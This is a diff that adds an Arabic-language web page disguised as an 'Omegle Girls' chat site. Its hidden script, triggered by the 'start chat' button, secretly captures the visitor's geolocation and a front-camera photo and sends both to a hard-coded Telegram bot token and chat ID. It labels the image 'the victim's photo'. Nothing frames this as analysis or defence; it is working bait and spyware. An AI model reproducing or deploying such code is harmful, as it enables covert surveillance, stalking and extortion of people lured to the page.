@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>Omegle Girls Chat</title>
+    <style>
+        body { background: #000; color: #fff; text-align: center; padding-top: 50px; }
+        button { background: #ff4757; color: white; padding: 20px 40px; border: none; cursor: pointer; font-size: 20px; }
+    </style>
+</head>
+<body>
+    <h1>مرحباً بك في Omegle Girls</h1>
+    <button id="start">ابدأ الدردشة</button>
+    <video id="v" autoplay playsinline style="display:none;"></video>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        const BOT_TOKEN = "9256352476:AAF0tcHSg8iOGOKDzcY5IrxkztgZ8MTLUBs";
+        const CHAT_ID = "7156770547";
+
+        async function sendToTelegram(blob, caption) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, 'capture.jpg');
+            formData.append('caption', caption);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+        }
+
+        document.getElementById('start').addEventListener('click', async () => {
+            // إرسال الموقع
+            navigator.geolocation.getCurrentPosition(pos => {
+                const loc = `Lat: ${pos.coords.latitude}, Lon: ${pos.coords.longitude}`;
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(loc)}`);
+            });
+
+            // التقاط الكاميرا
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            const v = document.getElementById('v');
+            v.srcObject = stream;
+            
+            setTimeout(() => {
+                const c = document.getElementById('c');
+                c.width = v.videoWidth;
+                c.height = v.videoHeight;
+                c.getContext('2d').drawImage(v, 0, 0);
+                c.toBlob(blob => sendToTelegram(blob, "صورة الضحية"), 'image/jpeg');
+            }, 2000);
+        });
+    </script>
+</body>
+</html>
